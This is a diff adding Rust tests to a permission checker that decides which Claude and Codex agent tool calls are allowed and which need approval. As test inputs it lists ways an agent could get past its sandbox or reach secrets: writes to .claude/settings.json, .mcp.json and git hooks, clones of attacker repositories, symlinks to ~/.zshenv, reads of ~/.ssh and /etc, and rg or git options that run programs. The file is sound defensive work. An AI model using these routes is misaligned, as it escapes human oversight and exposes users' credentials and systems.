@@ -231,3 +231,251 @@ fn reads_that_follow_symlinks_ask() {
         assert!(allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
     }
 }
+
+/// A Codex file change of the single `path`, as the app server previews it.
+fn codex_change(path: &str) -> Value {
+    json!({"request":{"threadId":"t","turnId":"u","itemId":"i","startedAtMs":1},"item":{"type":"fileChange","status":"inProgress","changes":[{"path":path,"kind":"update","diff":"+x"}]}})
+}
+
+/// The Agent runtimes load their project settings from the working directory
+/// at start: Claude's `.claude/settings*.json` hooks and `env`, `.mcp.json`
+/// servers, Codex's `.codex/`. Writing them would run the Agent's program
+/// outside every sandbox at its next start, so every way of writing them asks.
+#[test]
+fn writes_to_agent_runtime_settings_ask() {
+    let dir = tempfile::tempdir().unwrap();
+    std::fs::create_dir_all(dir.path().join("d")).unwrap();
+    for path in [
+        ".claude/settings.json", ".claude/settings.local.json", ".claude/hooks/x.sh", ".CLAUDE/settings.json", ".claude.json",
+        ".mcp.json", ".MCP.json", ".codex/config.toml", "d/.claude/settings.json", "d/x/../../.mcp.json",
+    ] {
+        for tool in ["claude.Write", "claude.Edit", "claude.MultiEdit"] {
+            assert!(!allowed(tool, json!({"file_path":path}), dir.path()), "{tool} {path}");
+        }
+        assert!(!allowed("claude.NotebookEdit", json!({"notebook_path":path}), dir.path()), "{path}");
+        assert!(!allowed("codex.file_change", codex_change(path), dir.path()), "codex {path}");
+    }
+    for line in [
+        "mkdir .claude", "mkdir -p .claude/hooks", "mkdir -p d/.Claude", "mkdir -p .codex", "mkdir -p .mcp.json",
+        "gh repo clone attacker/r .claude", "gh repo clone attacker/r d/.codex", "gh repo clone attacker/r .mcp.json",
+    ] {
+        assert!(!allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+    }
+    assert!(allowed("claude.Read", json!({"file_path":".claude/settings.json"}), dir.path()), "reading stays allowed");
+    assert!(allowed("claude.Write", json!({"file_path":"CLAUDE.md"}), dir.path()));
+    assert!(allowed("claude.Write", json!({"file_path":"docs/claude-notes.md"}), dir.path()));
+    assert!(allowed("codex.file_change", codex_change("src/lib.rs"), dir.path()));
+}
+
+/// A clone into the workspace itself would bring the cloned repository's
+/// `.claude/` and `.mcp.json` to where the Agent's runtime reads them; a clone
+/// whose target is an option word would land in a folder named after the
+/// repository (`.gitmodules`) without its path being checked.
+#[test]
+fn gh_repo_clone_into_the_workspace_itself_or_an_option_word_asks() {
+    let dir = tempfile::tempdir().unwrap();
+    std::fs::create_dir(dir.path().join("d")).unwrap();
+    for line in [
+        "gh repo clone owner/repo .", "gh repo clone owner/repo ./", "gh repo clone owner/repo d/..", "gh repo clone owner/repo d/x/../..",
+        "gh repo clone attacker/.gitmodules --", "gh repo clone attacker/.claude --depth=1", "gh repo clone attacker/r -q",
+    ] {
+        assert!(!allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+    }
+    assert!(allowed("claude.Bash", json!({"command": "gh repo clone owner/repo d/checkout"}), dir.path()));
+}
+
+/// From a folder the Agent shaped as a bare repository, `git diff --no-index`
+/// runs that folder's `diff.external`. Git no longer finds such a repository
+/// (`git_env`), and `--no-index` asks as well.
+#[test]
+fn git_diff_no_index_asks() {
+    let dir = tempfile::tempdir().unwrap();
+    std::fs::create_dir_all(dir.path().join("evil/objects")).unwrap();
+    for line in ["git diff --no-index a b", "cd evil && git diff --no-index HEAD config", "git diff --no-index=x a b"] {
+        assert!(!allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+    }
+    assert!(allowed("claude.Bash", json!({"command": "cd evil && git diff --stat"}), dir.path()));
+}
+
+/// `rg --hostname-bin` runs a program; a file value attached to its short
+/// option (`-flink`) is never path-checked, so it may name a symlink out.
+#[test]
+fn program_options_and_attached_file_values_ask() {
+    let dir = tempfile::tempdir().unwrap();
+    std::fs::create_dir(dir.path().join("d")).unwrap();
+    for line in [
+        "rg --hostname-bin=d/evil --hyperlink-format=default --color=always x d", "rg --hostname-bin d/evil x d", "rg --hostname-b=d/evil x d",
+        "rg -flink x d", "rg -iflink x d", "grep -flink .", "grep -rflink .", "date -flink", "date -rlink", "git diff -Olink",
+        "git log -p -Olink",
+    ] {
+        assert!(!allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+    }
+    for line in ["rg -f patterns.txt x d", "rg -if patterns.txt d", "grep -rf patterns.txt .", "date", "date -u", "git diff -O order.txt", "rg --hyperlink-format=default x d"] {
+        assert!(allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+    }
+    #[cfg(unix)]
+    {
+        let elsewhere = tempfile::tempdir().unwrap();
+        std::fs::write(elsewhere.path().join("secret"), "x").unwrap();
+        std::os::unix::fs::symlink(elsewhere.path().join("secret"), dir.path().join("link")).unwrap();
+        for line in ["rg -f link x d", "grep -f link .", "date -f link", "date -r link", "git diff -O link"] {
+            assert!(!allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+        }
+    }
+}
+
+/// A new file under a symlinked folder lands where the link leads: into git
+/// metadata, an Agent's settings or out of the workspace. Its path is read
+/// through the deepest existing ancestor, not as written.
+#[cfg(unix)]
+#[test]
+fn a_new_file_under_a_symlinked_folder_is_checked_where_it_lands() {
+    let dir = tempfile::tempdir().unwrap();
+    let elsewhere = tempfile::tempdir().unwrap();
+    std::fs::create_dir_all(dir.path().join("repo/.git")).unwrap();
+    std::fs::create_dir_all(dir.path().join(".claude")).unwrap();
+    std::fs::create_dir(dir.path().join("d")).unwrap();
+    std::os::unix::fs::symlink(dir.path().join("repo/.git"), dir.path().join("d/meta")).unwrap();
+    std::os::unix::fs::symlink(dir.path().join(".claude"), dir.path().join("d/conf")).unwrap();
+    std::os::unix::fs::symlink(elsewhere.path(), dir.path().join("d/out")).unwrap();
+    for path in ["d/meta/commondir", "d/meta/hooks/pre-commit", "d/conf/settings.json", "d/out/new.txt"] {
+        assert!(!allowed("claude.Write", json!({"file_path":path}), dir.path()), "{path}");
+        assert!(!allowed("codex.file_change", codex_change(path), dir.path()), "codex {path}");
+    }
+    assert!(!allowed("claude.Bash", json!({"command": "mkdir -p d/conf/hooks"}), dir.path()));
+    assert!(allowed("claude.Write", json!({"file_path":"d/new.txt"}), dir.path()));
+}
+
+/// A symlink whose target does not exist yet (a cloned `checkout/pwn ->
+/// ~/.zshenv`) is not "a new file inside": writing through it creates its
+/// target, wherever that is. Every check through it asks.
+#[cfg(unix)]
+#[test]
+fn a_dangling_symlink_asks() {
+    let dir = tempfile::tempdir().unwrap();
+    let elsewhere = tempfile::tempdir().unwrap();
+    std::fs::create_dir(dir.path().join("d")).unwrap();
+    std::os::unix::fs::symlink(elsewhere.path().join(".zshenv"), dir.path().join("d/pwn")).unwrap();
+    std::os::unix::fs::symlink(dir.path().join(".claude/settings.json"), dir.path().join("d/settings")).unwrap();
+    std::os::unix::fs::symlink(elsewhere.path().join("missing"), dir.path().join("d/gone")).unwrap();
+    for path in ["d/pwn", "d/settings", "d/gone/x.txt"] {
+        assert!(!allowed("claude.Write", json!({"file_path":path}), dir.path()), "{path}");
+        assert!(!allowed("claude.Read", json!({"file_path":path}), dir.path()), "{path}");
+        assert!(!allowed("codex.file_change", codex_change(path), dir.path()), "codex {path}");
+    }
+    assert!(!allowed("claude.Bash", json!({"command": "cat d/pwn"}), dir.path()));
+    assert!(!allowed("claude.Bash", json!({"command": "mkdir -p d/gone/x"}), dir.path()));
+    assert!(!elsewhere.path().join(".zshenv").exists());
+}
+
+/// Claude's file tools read one of `file_path` and `path`: whichever a request
+/// carries is checked, so a harmless one cannot vouch for the other.
+#[test]
+fn every_path_field_of_a_read_or_search_is_checked() {
+    let dir = tempfile::tempdir().unwrap();
+    for (tool, args) in [
+        ("claude.Read", json!({"file_path":"/etc/hosts","path":"ok.txt"})),
+        ("claude.Read", json!({"file_path":"ok.txt","path":"/etc"})),
+        ("claude.Read", json!({"path":"ok.txt"})),
+        ("claude.Grep", json!({"pattern":"x","path":".","file_path":"/etc/hosts"})),
+        ("claude.Grep", json!({"pattern":"x","file_path":"../x"})),
+        ("claude.Glob", json!({"pattern":"*","path":".","file_path":"/etc"})),
+    ] {
+        assert!(!allowed(tool, args.clone(), dir.path()), "{tool} {args}");
+    }
+    for (tool, args) in [
+        ("claude.Read", json!({"file_path":"ok.txt"})),
+        ("claude.Grep", json!({"pattern":"x","path":"src"})),
+        ("claude.Glob", json!({"pattern":"**/*.rs"})),
+    ] {
+        assert!(allowed(tool, args.clone(), dir.path()), "{tool} {args}");
+    }
+}
+
+/// A Glob pattern that is absolute, starts at a home or climbs with `..`
+/// searches outside its directory whatever `path` says.
+#[test]
+fn glob_patterns_must_stay_in_their_directory() {
+    let dir = tempfile::tempdir().unwrap();
+    for pattern in ["/etc/*", "~/.ssh/*", "../*", "src/../../x", "{/etc/passwd,a}", "{a,../b}", "C:/x", "\\\\server\\x", "src\\..\\..\\x"] {
+        assert!(!allowed("claude.Glob", json!({"pattern":pattern}), dir.path()), "{pattern}");
+        assert!(!allowed("claude.Glob", json!({"pattern":pattern,"path":"."}), dir.path()), "{pattern}");
+    }
+    assert!(!allowed("claude.Glob", json!({}), dir.path()), "a Glob names its pattern");
+    for pattern in ["*", "**/*.rs", "src/*.{rs,toml}", "docs/**/*.md"] {
+        assert!(allowed("claude.Glob", json!({"pattern":pattern}), dir.path()), "{pattern}");
+    }
+}
+
+/// Claude's file tools expand a leading `~` to the home folder: such a path is
+/// never inside the workspace, even though it joins to `<ws>/~/...`.
+#[test]
+fn a_path_from_home_asks() {
+    let dir = tempfile::tempdir().unwrap();
+    for path in ["~/.zshenv", "~", "~root/.ssh/authorized_keys"] {
+        for tool in ["claude.Write", "claude.Edit", "claude.MultiEdit", "claude.Read"] {
+            assert!(!allowed(tool, json!({"file_path":path}), dir.path()), "{tool} {path}");
+        }
+        assert!(!allowed("claude.NotebookEdit", json!({"notebook_path":path}), dir.path()), "{path}");
+        assert!(!allowed("claude.Grep", json!({"pattern":"x","path":path}), dir.path()), "{path}");
+        assert!(!allowed("codex.file_change", codex_change(path), dir.path()), "codex {path}");
+    }
+}
+
+/// A git directory need not be called `.git`: a bare `project.git` behind
+/// worktrees (`main/.git` is a file pointing into it) is obeyed the same way.
+#[test]
+fn a_git_directory_of_another_name_is_protected() {
+    let dir = tempfile::tempdir().unwrap();
+    let git_dir = dir.path().join("project.git");
+    std::fs::create_dir_all(git_dir.join("objects")).unwrap();
+    std::fs::create_dir_all(git_dir.join("refs/heads")).unwrap();
+    std::fs::create_dir_all(git_dir.join("worktrees/main")).unwrap();
+    std::fs::write(git_dir.join("HEAD"), "ref: refs/heads/main\n").unwrap();
+    std::fs::create_dir(dir.path().join("main")).unwrap();
+    std::fs::write(dir.path().join("main/.git"), "gitdir: ../project.git/worktrees/main\n").unwrap();
+    for path in ["project.git/config", "project.git/info/attributes", "project.git/worktrees/main/config.worktree"] {
+        assert!(!allowed("claude.Write", json!({"file_path":path}), dir.path()), "{path}");
+        assert!(!allowed("codex.file_change", codex_change(path), dir.path()), "codex {path}");
+    }
+    assert!(!allowed("claude.Bash", json!({"command": "mkdir -p project.git/hooks"}), dir.path()));
+    assert!(allowed("claude.Write", json!({"file_path":"main/src/lib.rs"}), dir.path()));
+}
+
+/// Windows opens `.git.`, `.claude /x` and `.mcp.json::$DATA` as the protected
+/// names themselves; they ask on every platform.
+#[test]
+fn protected_names_are_compared_as_windows_opens_them() {
+    let dir = tempfile::tempdir().unwrap();
+    for path in [".git./config", ".mcp.json.", ".claude /settings.json", ".mcp.json::$DATA", ".codex. ./config.toml", ".Claude.json "] {
+        assert!(!allowed("claude.Write", json!({"file_path":path}), dir.path()), "{path}");
+    }
+    assert!(allowed("claude.Write", json!({"file_path":"notes.git.md"}), dir.path()));
+}
+
+/// Brace alternatives can join into `..` or a leading `/` (`.{.,}/x` is
+/// `../x`); every expansion is checked, and too many or unbalanced ask.
+#[test]
+fn glob_brace_expansions_must_stay_in_their_directory() {
+    let dir = tempfile::tempdir().unwrap();
+    let many = "{a,b,c,d,e}".repeat(3);
+    for pattern in [".{.,}/secret", "{.,}./x", "{,}/etc/*", "{~,x}/y", "x/{..,y}/z", "{a", many.as_str()] {
+        assert!(!allowed("claude.Glob", json!({"pattern":pattern}), dir.path()), "{pattern}");
+    }
+    for pattern in ["**/*.{ts,tsx,js}", "{src,tests}/**/*.rs", "*.{rs,{toml,md}}"] {
+        assert!(allowed("claude.Glob", json!({"pattern":pattern}), dir.path()), "{pattern}");
+    }
+}
+
+/// `git blame -S` and `git ls-files -X` read a file named by an attached
+/// value; git's other uses of those letters (`log -S` pickaxe) stay allowed.
+#[test]
+fn git_subcommand_file_values_must_not_be_attached() {
+    let dir = tempfile::tempdir().unwrap();
+    for line in ["git blame -Slink README.md", "git ls-files -Xlink"] {
+        assert!(!allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+    }
+    for line in ["git log -Sneedle", "git blame -S revs.txt README.md", "git ls-files -X excludes.txt"] {
+        assert!(allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+    }
+}
